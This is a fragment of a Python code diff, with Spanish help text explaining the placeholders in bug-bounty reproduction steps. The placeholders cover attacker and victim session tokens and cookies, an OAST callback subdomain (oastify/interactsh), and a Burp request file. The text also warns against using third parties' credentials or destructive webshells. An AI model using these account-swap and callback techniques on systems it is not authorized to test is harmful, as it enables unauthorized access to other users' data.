+        "- <TOKEN_DE_A>: el token o cookie de sesión de tu Cuenta A (atacante). Cópialo de las "
+        "DevTools (pestaña Network > cabeceras: Authorization o Cookie) o de Burp HTTP history.\n"
+        "- <TOKEN_DE_B> / <TOKEN-USUARIO-NORMAL>: el token de sesión de la Cuenta B (víctima) o de "
+        "un usuario sin privilegios.\n"
+        "- <COOKIE_DE_A>: el valor completo de la cookie de sesión de la Cuenta A.\n"
+        "- <tu-usuario>: tu nombre de usuario/alias en el programa (se usa en la cabecera "
+        "User-Agent para identificarte como investigador autorizado).\n"
+        "- <TU-ID>.oastify.com: tu subdominio único de Burp Collaborator / interactsh (copialo de la "
+        "pestaña Collaborator de Burp o ejecuta interactsh-client).\n"
+        "- <CUPONUNICO>: un cupón/saldo que tú mismo creaste y que solo tú puedes canjear.\n"
+        "- request.txt: un fichero con la petición vulnerable copiada desde Burp (clic derecho > "
+        "Copy to file).\n"
+        "Nunca pongas credenciales reales de terceros, ni datos personales de usuarios ajenos, ni "
+        "webshells destructivas. Todo se prueba con tus propias cuentas de prueba y PoCs inocuos."
+    )
 
 
 def reference_text(category: str, finding: dict) -> str:
@@ -587,6 +785,8 @@ def reference_text(category: str, finding: dict) -> str:
              "sin reducir el nivel de detalle ni omitir pasos de Burp/cuentas:"]
     for i, st in enumerate(steps, 1):
         lines.append(f"{i}. {st['title']}\n{st['detail']}")
+        if st.get("expected"):
+            lines.append(f"   esperas encontrar: {st['expected']}")
         if st.get("command"):
             lines.append(f"   comando: {st['command']}")
     return "\n".join(lines)
